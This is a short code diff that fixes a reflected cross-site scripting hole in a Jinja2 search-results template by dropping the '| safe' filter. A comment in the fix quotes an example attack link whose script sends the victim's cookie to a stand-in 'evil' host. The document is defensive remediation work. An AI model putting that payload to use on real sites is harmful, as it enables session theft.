@@ -11,7 +11,13 @@
     </form>
 
     {% if query %}
-        <h2>Results for: {{ query | safe }}</h2>
+        {#
+          [H-06 FIX] Was `{{ query | safe }}`. A link like
+          /tasks/search?q=<script>document.location='//evil/'+document.cookie</script>
+          ran in the victim's session on click. Same one-word fix as H-05:
+          drop `| safe`, let Jinja2 autoescape.
+        #}
+        <h2>Results for: {{ query }}</h2>
     {% endif %}
 
     {% if tasks %}
